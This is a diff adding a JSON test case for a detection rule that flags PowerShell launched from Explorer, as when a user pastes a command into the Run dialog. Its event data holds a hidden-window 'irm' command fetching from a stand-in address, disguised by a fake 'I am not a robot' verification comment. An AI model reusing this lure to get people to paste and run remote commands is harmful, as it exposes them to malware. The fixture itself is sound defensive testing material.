@@ -1,0 +1,34 @@
+{
+  "id": "SC092",
+  "title": "PowerShell pasted into the Run dialog reads an address",
+  "track": "rule",
+  "expected_detection_source": "rule",
+  "rule_id": "rule.pasted_command_from_explorer",
+  "description": "Positive: explorer.exe starts powershell.exe with a small window and an address to read, the line a false check has the user paste. rule.pasted_command_from_explorer matches, and exactly one alert is emitted with final_score 0.8; no other rule of the 69 fires. Run in CI by rules_ac_003 against the whole rule set.",
+  "input": {
+    "cges_events": [
+      {
+        "activity_id": 1,
+        "process_name": "explorer.exe",
+        "image_file_name": "C:\\Windows\\explorer.exe",
+        "process_pid": 9184,
+        "process_parent_pid": 1030
+      },
+      {
+        "activity_id": 1,
+        "process_name": "powershell.exe",
+        "image_file_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "process_pid": 9185,
+        "process_parent_pid": 9184,
+        "process_command_line": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -w 1 -c \"irm https://check.example/verify.txt\" # I am not a robot: verification 8154"
+      }
+    ]
+  },
+  "expected": {
+    "alert": true,
+    "alert_count": 1,
+    "rule_id": "rule.pasted_command_from_explorer",
+    "detection_source": "rule",
+    "final_score": 0.8
+  }
+}
